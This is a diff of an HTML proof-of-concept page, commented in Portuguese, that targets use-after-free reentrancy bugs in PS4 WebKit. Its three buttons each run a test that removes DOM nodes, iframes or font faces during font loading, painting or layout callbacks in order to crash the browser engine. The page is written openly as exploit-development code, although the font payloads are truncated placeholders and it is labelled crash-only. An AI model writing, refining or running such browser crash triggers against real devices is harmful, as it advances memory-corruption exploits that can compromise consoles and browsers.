@@ -1,61 +1,175 @@
 <!DOCTYPE html>
 <html>
-<head><meta charset="utf-8"><title>UAF Test B - CSSFontFace</title></head>
+<head>
+<meta charset="utf-8">
+<title>PS4 WebKit Reentrancy UAF PoC (crash-only)</title>
+<style>
+  body { font-family: monospace; background:#111; color:#eee; padding:20px; margin:0; }
+  h1 { font-size:16px; }
+  h2 { font-size:14px; margin-top:20px; color:#6af; }
+  button { display:block; width:100%; padding:12px; margin:6px 0;
+           background:#1a1a1a; color:#0f0; border:1px solid #444;
+           cursor:pointer; font-size:12px; text-align:left; font-family:monospace; }
+  button:hover { background:#2a2a2a; }
+  #log { background:#000; border:1px solid #333; padding:10px; height:350px;
+         overflow:auto; font-size:11px; white-space:pre-wrap; }
+  .log-err { color:#f66; } .log-ok { color:#0f0; }
+  .log-info { color:#6af; } .log-warn { color:#ff0; }
+</style>
+</head>
 <body>
-<button id="btn">Test B: CSSFontFace UAF (crash-only)</button>
-<div id="log" style="margin-top:10px; border:1px solid #ccc; padding:5px; height:200px; overflow:auto;"></div>
+<h1>PS4 WebKit Reentrancy UAF PoC (crash-only)</h1>
+<p style="font-size:12px;color:#6af;">Rode um teste por vez e recarregue a página entre eles.</p>
+
+<button id="btnT1">T1: RenderLayer::paintList reentrância via ::highlight + FontFace + remoção de irmão</button>
+<button id="btnT2">T2: CSSFontFace::iterateClients reentrância via getter 'then' que remove cliente</button>
+<button id="btnT3">T3: Document::updateLayout reentrância via execCommand + matchMedia listener</button>
+
+<h2>Log</h2>
+<div id="log"></div>
+
 <script>
-function log(msg) {
-    var el = document.getElementById('log');
-    el.innerHTML += msg + '<br>';
-    el.scrollTop = el.scrollHeight;
-}
+(function(){
+  'use strict';
+  var logEl = document.getElementById('log');
+  function log(msg, cls){
+    var d = document.createElement('div');
+    d.className = 'log-' + (cls || 'info');
+    d.textContent = '[' + new Date().toISOString().substr(11,12) + '] ' + msg;
+    logEl.appendChild(d);
+    logEl.scrollTop = logEl.scrollHeight;
+  }
 
-document.getElementById('btn').onclick = function() {
-    log('Iniciando teste CSSFontFace...');
-
-    // 1. Cria uma fonte via data URL (curta para carregamento síncrono)
-    var fontData = 'data:font/ttf;base64,AAEAAA...'; // Uma fonte TTF mínima (base64 truncado)
-    var fontFace = new FontFace('UAFTestFont', 'url(' + fontData + ')');
-
-    // 2. Adiciona ao documento (opcional, mas pode ajudar a gerenciar o ciclo de vida)
+  /* ---------- T1: RenderLayer::paintList reentrancy ---------- */
+  function test1(){
+    // 1. Cria uma fonte via data: URL (carregamento pode ser síncrono em worker)
+    var fontData = 'data:font/ttf;base64,AAEAAA...'; // TTF mínimo (truncado; use um válido)
+    var fontFace = new FontFace('ReentrancyFont', 'url(' + fontData + ')');
     document.fonts.add(fontFace);
 
-    // 3. Tenta carregar a fonte
-    log('Carregando fonte...');
-    fontFace.load().then(function(loadedFont) {
-        log('Fonte carregada com sucesso (Promise resolvida).');
-        // A reentrância ocorre aqui: o código do usuário é executado
-        // enquanto o motor pode ainda estar processando a fonte.
-        // A chamada a add() abaixo pode limpar o cache e destruir objetos.
-        log('Chamando document.fonts.add() na Promise...');
-        try {
-            // Tenta adicionar novamente para forçar a limpeza do cache
-            document.fonts.add(loadedFont);
-            // Também tenta remover e adicionar outra fonte para agitar o cache
-            document.fonts.delete(loadedFont);
-            document.fonts.add(new FontFace('AnotherFont', 'local("Arial")'));
-        } catch(e) {
-            log('Erro na reentrância da Promise: ' + e);
-        }
-    }).catch(function(err) {
-        log('Erro ao carregar fonte: ' + err);
+    // 2. Cria elementos com text-shadow usando unidade 'ch' (depende da métrica da fonte)
+    var container = document.createElement('div');
+    container.style.cssText = 'position:relative; width:200px; height:200px;';
+    document.body.appendChild(container);
+
+    var target = document.createElement('div');
+    target.textContent = '0000000000';
+    target.style.cssText = 'font-family: ReentrancyFont, monospace; font-size:16px; text-shadow: 1ch 1ch 0 #f00;';
+    container.appendChild(target);
+
+    var sibling = document.createElement('div');
+    sibling.textContent = 'SIBLING';
+    sibling.style.cssText = 'width:50px; height:50px; background:blue;';
+    container.appendChild(sibling);
+
+    // 3. Aplica ::highlight() no target (CSS Highlight API pode não existir no PS4)
+    try {
+      if (CSS.highlights && Highlight) {
+        var range = new Range();
+        range.selectNodeContents(target);
+        var highlight = new Highlight(range);
+        CSS.highlights.set('reentrancy', highlight);
+      } else {
+        log('T1: CSS Highlight API não suportada (esperado em WebKit antigo)', 'warn');
+        return;
+      }
+    } catch(e) { log('T1 Highlight erro: ' + e, 'warn'); }
+
+    // 4. Quando a fonte carregar, remove o sibling (reentrância durante pintura)
+    fontFace.load().then(function(loadedFont){
+      log('T1: FontFace carregada, removendo sibling...', 'ok');
+      try { container.removeChild(sibling); } catch(e){}
+      // Força repintura
+      container.offsetHeight;
+    }).catch(function(err){
+      log('T1 FontFace load erro: ' + err, 'warn');
     });
 
-    // 4. Também tenta uma abordagem síncrona para ver se o carregamento é imediato
-    setTimeout(function() {
-        log('Tentativa síncrona via document.fonts.load()...');
-        try {
-            document.fonts.load('12px UAFTestFont').then(function(fonts) {
-                log('document.fonts.load() resolveu.');
-                // Tenta reentrar aqui também
-                document.fonts.add(new FontFace('SyncTest', 'local("Times")'));
-            });
-        } catch(e) {
-            log('Erro em document.fonts.load(): ' + e);
-        }
-    }, 0);
-};
+    // 5. Força layout/pintura
+    container.offsetHeight;
+    document.body.offsetHeight;
+
+    setTimeout(function(){
+      try { container.parentNode && container.parentNode.removeChild(container); } catch(e){}
+      log('T1: concluído.', 'info');
+    }, 200);
+  }
+
+  /* ---------- T2: CSSFontFace::iterateClients reentrancy ---------- */
+  function test2(){
+    var fontData = 'data:font/ttf;base64,AAEAAA...'; // TTF mínimo válido
+    var fontFace = new FontFace('IterateClientsFont', 'url(' + fontData + ')');
+    document.fonts.add(fontFace);
+
+    // 1. Substitui o método 'then' da Promise retornada por fontFace.load()
+    //    para executar script durante a notificação de clientes.
+    var originalLoad = fontFace.load.bind(fontFace);
+    fontFace.load = function(){
+      var promise = originalLoad();
+      // Monkeypatch do 'then' para executar código quando a Promise for resolvida
+      var originalThen = promise.then.bind(promise);
+      promise.then = function(onFulfilled, onRejected){
+        var wrappedOnFulfilled = function(value){
+          // Este código roda dentro de CSSFontFace::setStatus -> iterateClients
+          log('T2: getter then executando, removendo FontFace de document.fonts...', 'ok');
+          try { document.fonts.delete(fontFace); } catch(e){}
+          return onFulfilled ? onFulfilled(value) : value;
+        };
+        return originalThen(wrappedOnFulfilled, onRejected);
+      };
+      return promise;
+    };
+
+    // 2. Dispara o carregamento
+    fontFace.load().then(function(){
+      log('T2: Promise resolvida (callback externo).', 'info');
+    }).catch(function(err){
+      log('T2: erro: ' + err, 'warn');
+    });
+
+    setTimeout(function(){
+      try { document.fonts.delete(fontFace); } catch(e){}
+      log('T2: concluído.', 'info');
+    }, 200);
+  }
+
+  /* ---------- T3: Document::updateLayout reentrancy ---------- */
+  function test3(){
+    // 1. Cria um iframe que será removido durante o layout
+    var iframe = document.createElement('iframe');
+    iframe.style.cssText = 'width:100px; height:100px;';
+    document.body.appendChild(iframe);
+
+    // 2. Registra um listener de matchMedia que será chamado durante updateLayout
+    var mediaQuery = window.matchMedia('(min-width: 1px)');
+    var listener = function(mq){
+      log('T3: matchMedia listener disparado durante layout, removendo iframe...', 'ok');
+      try { if (iframe.parentNode) iframe.parentNode.removeChild(iframe); } catch(e){}
+    };
+    if (mediaQuery.addListener) mediaQuery.addListener(listener);
+
+    // 3. Executa um comando de edição que chama updateLayoutIgnorePendingStylesheets
+    try {
+      document.execCommand('fontSize', false, '7');
+    } catch(e) { log('T3 execCommand erro: ' + e, 'warn'); }
+
+    // 4. Força layout adicional
+    document.body.offsetHeight;
+
+    setTimeout(function(){
+      try { if (iframe.parentNode) iframe.parentNode.removeChild(iframe); } catch(e){}
+      if (mediaQuery.removeListener) mediaQuery.removeListener(listener);
+      log('T3: concluído.', 'info');
+    }, 200);
+  }
+
+  /* ---------- Ligar botões ---------- */
+  document.getElementById('btnT1').addEventListener('click', test1);
+  document.getElementById('btnT2').addEventListener('click', test2);
+  document.getElementById('btnT3').addEventListener('click', test3);
+
+  log('Carregado. Escolha um teste por vez.', 'ok');
+})();
 </script>
 </body>
 </html>
